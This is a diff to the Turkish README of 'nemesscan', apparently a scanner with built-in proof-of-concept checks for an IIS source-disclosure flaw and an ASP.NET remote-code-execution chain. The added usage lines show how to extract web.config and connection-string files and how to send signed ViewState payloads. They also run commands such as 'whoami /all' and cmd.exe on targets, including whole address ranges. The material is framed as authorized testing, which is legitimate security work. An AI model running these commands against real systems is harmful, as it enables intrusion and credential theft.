@@ -158,17 +158,111 @@ Programı bu dizinden `./nemesscan` olarak çalıştırın veya dizini `PATH` de
 
 ## Kullanım
 
+### Temel tarama
+
 ```sh
+# Tek host (varsayılan portlar: 80,443,8080)
 ./nemesscan --target 192.0.2.10
+
+# CIDR aralığı
 ./nemesscan --target 192.0.2.0/24
+
+# Hostname / URL (URL kendi portunu korur, Host/SNI gönderilir)
 ./nemesscan --target www.example.com
-./nemesscan --target http://www.example.com
-./nemesscan --target https://www.example.com
-./nemesscan -f targets.txt --port 80,443,8080
-./nemesscan --target 192.0.2.10 --port 8080-8082 --json
+./nemesscan --target https://www.example.com/app
+
+# Dosyadan hedef + özel port/aralık
+./nemesscan -f targets.txt --port 80,443,8080,8443,8000-8010
+
+# JSON / JSONL çıktı
+./nemesscan --target 192.0.2.10 --json
+./nemesscan --target 192.0.2.10 --jsonl
+```
+
+### PoC doğrulaması (yalnızca yetkili test)
+
+```sh
+# Tüm yerleşik PoC'leri otomatik çalıştır (CVE-2026-142748 + CVE-2026-105519)
 ./nemesscan --target 192.0.2.10 --poc enable
-./nemesscan --target 192.0.2.10 --poc enable --cmd "whoami /all"
-./nemesscan --target 192.0.2.0/24 --fresh
+
+# Yalnızca CVE-2026-105519 disclosure probe
+./nemesscan --target 192.0.2.10 --poc 105519
+
+# Yalnızca CVE-2026-142748 RCE doğrulaması
+./nemesscan --target 192.0.2.10 --poc 142748
+
+# İkisini açıkça seç
+./nemesscan --target 192.0.2.10 --poc 142748,105519
+```
+
+### CVE-2026-105519 (IIS path-equivalence kaynak ifşası)
+
+```sh
+# Varsayılan otomatik probe (web.config ifşası dener)
+./nemesscan --target https://iis.example --poc 105519
+
+# Belirli bir korumalı dosyayı probe et
+./nemesscan --target https://iis.example --poc 105519 --poc-105519-file web.config
+
+# Birden fazla dosya dene (ilk doğrulanan/preflight geçen sonuçta durur)
+./nemesscan --target https://iis.example --poc 105519 \
+  --poc-105519-file web.config \
+  --poc-105519-file connectionstrings.config
+
+# Beklenen SHA-256 ile kesin doğrulama (upstream tarzı kanıt)
+./nemesscan --target https://iis.example --poc 105519 \
+  --poc-105519-file web.config \
+  --poc-105519-sha256 <web.config-icin-64-hex-sha256>
+
+# Güvenli ViewState preflight (gadget payload gönderilmez)
+# web.config ifşa olduysa ve literal machineKey varsa, yakalanan __VIEWSTATE
+# değerinin legacy SHA1 MAC preflight'ını geçip geçmediğini kontrol eder.
+./nemesscan --target https://iis.example --poc 105519 \
+  --poc-105519-file web.config \
+  --poc-105519-viewstate-page /viewstate.aspx
+
+# Açık RCE payload gönderimi (yalnızca yetkili test, yürütme teyidi gerekir)
+# Preflight geçmiş olmalı; komutun gözlemlenebilir bir yan etkisi olmalıdır.
+./nemesscan --target https://iis.example --poc 105519 \
+  --poc-105519-file web.config \
+  --poc-105519-viewstate-page /viewstate.aspx \
+  --poc-105519-rce \
+  --poc-105519-exe "C:\\Windows\\System32\\cmd.exe" \
+  --poc-105519-args "/c whoami > C:\\Windows\\Temp\\cve-2026-105519-marker.txt"
+```
+
+### CVE-2026-142748 (ASP.NET Framework RCE zinciri)
+
+```sh
+# Sabit whoami doğrulaması (varsayılan)
+./nemesscan --target 192.0.2.10 --poc 142748
+
+# Özel komut çalıştır ve stdout/stderr yazdır
+./nemesscan --target 192.0.2.10 --poc 142748 --cmd "whoami /all"
+
+# Varsayılan olmayan hedefler için landing/base-path/traversal ayarı
+./nemesscan --target https://app.example --poc 142748 \
+  --base-path /owa/auth \
+  --dots 12 \
+  --max-segment 260 \
+  --read-retries 5
+
+# Özel WinSxS landing listesi kullan
+./nemesscan --target 192.0.2.10 --poc 142748 --winsxs-file ./winsxs.txt
+```
+
+### Operasyonel örnekler
+
+```sh
+# PoC audit kaydı (JSONL, secret key materyali içermez)
+./nemesscan --target 192.0.2.0/24 --poc all --audit-log ./poc-audit.jsonl
+
+# Resume güvenli tarama (varsayılan). Önceki ilerlemeyi silmek için --fresh.
+./nemesscan --file targets.txt --poc all
+./nemesscan --file targets.txt --poc all --fresh
+
+# Test/lab assumption modu (yalnızca header; yamanın eksik olduğunun kanıtı değil)
+./nemesscan --target 192.0.2.10 --assume-confirmed
 ```
 
 Hedef bir IP adresi, CIDR öneki, ana makine adı veya `http://` / `https://` URL'sidir. Dosyada satır başına bir hedef yazılır. Boş satırlar ve `#` ile başlayan satırlar yok sayılır.
@@ -211,17 +305,25 @@ Durum dosyası hedef adresleri, hesap adları ve komut çıktısı içerebilir v
 | `--timeout` | Parmak izi ve PoC istekleri için HTTP zaman aşımı. Varsayılan `5s` (100ms–60s). |
 | `--concurrency` | Bağlantı havuzu ve parmak izi havuzu için işçi sayısı. Varsayılan 256, en fazla 512. |
 | `--json` | Makinece okunur raporu standart çıktıya yazar. |
+| `--jsonl` | Her sonuç için tek satırlık JSON (JSONL) yazar. |
 | `--open-only` | Uyumluluk için durur. Metin rapor zaten port satırı basmaz. |
 | `--assume-confirmed` | Her exposure candidate kaydını `confirmed` sayar. Yalnızca test ve laboratuvar koşuları içindir; başlıklar güncellemenin eksik olduğunu kanıtlamaz. |
 | `--fresh` | Kaydedilmiş ilerlemeyi yok sayıp siler ve taramaya baştan başlar. |
-| `--poc` | `--poc enable` kontrolü çalıştırır ve `affected` değerini doldurur. Başka bir değer kullanım hatasıdır. Varsayılan kapalıdır. |
-| `--cmd` | `whoami` yerine çalıştırılacak komut. `--poc enable` gerektirir. Standart çıktı ve hata çıktısı konak başına yazdırılır. |
+| `--poc` | PoC seçimi: `enable`/`all` (tüm yerleşik kontroller), `none` veya virgüllü liste (`142748`, `105519`). Varsayılan kapalıdır. |
+| `--cmd` | CVE-2026-142748 için `whoami` yerine çalıştırılacak komut. `--poc enable`/`142748`/`all` gerektirir. Standart çıktı ve hata çıktısı konak başına yazdırılır. |
 | `--winsxs` | WinSxS iniş dizini adı veya sayfa yolu, birden fazla kez verilebilir. Gömülü listeyi değiştirir. |
 | `--winsxs-file` | İniş adaylarını gömülü liste yerine bu dosyadan okur. |
 | `--base-path` | Uygulama sanal dizini, örnek `/owa/auth`. Varsayılan `/`. |
 | `--dots` | `...` dolaşma segmenti sayısı. Varsayılan 8; derin webroot için artırın. |
 | `--max-segment` | http.sys `UrlSegmentMaxLength`. Varsayılan 260; yalnızca hedef bu kayıt değerini değiştirdiyse artırın. |
 | `--read-retries` | İniş sayfası başına geri okuma denemesi. Varsayılan 3 (1–10). |
+| `--poc-105519-file` | CVE-2026-105519 için probe edilecek korumalı dosya (tekrarlanabilir). Varsayılan: `web.config`. |
+| `--poc-105519-sha256` | Kesin CVE-2026-105519 doğrulaması için beklenen dosya SHA-256 değeri. |
+| `--poc-105519-viewstate-page` | Güvenli legacy ViewState MAC preflight için ASP.NET sayfa yolu (gadget payload göndermez). |
+| `--poc-105519-rce` | Açık mod: preflight geçerse imzalı ViewState payload’u POST eder. `--poc-105519-viewstate-page` ve `--poc-105519-exe` gerektirir; yürütme yan etki ile doğrulanmalıdır. |
+| `--poc-105519-exe` | `--poc-105519-rce` için çalıştırılacak dosya (yalnızca yetkili test). |
+| `--poc-105519-args` | `--poc-105519-rce` için argümanlar. |
+| `--audit-log` | PoC eylemleri için JSONL audit kayıtlarını bu dosyaya ekler. |
 
 443 ve 8443 önce HTTPS dener. Diğer portlarda önce HTTP, sonra HTTPS denenir. Yönlendirmeler izlenmez. Varsayılan olarak yalnızca `GET /` gönderilir; `--poc enable` aşağıda anlatılan iki doğrulama isteğini ekler. Bağlantılar doğrudan kurulur. Hedefler sıklıkla IP adresi veya kendinden imzalı sunucu olduğu için TLS sertifikası doğrulanmaz; ana makine adı hedeflerinde ad yine SNI ve `Host` başlığı için gönderilir.
 
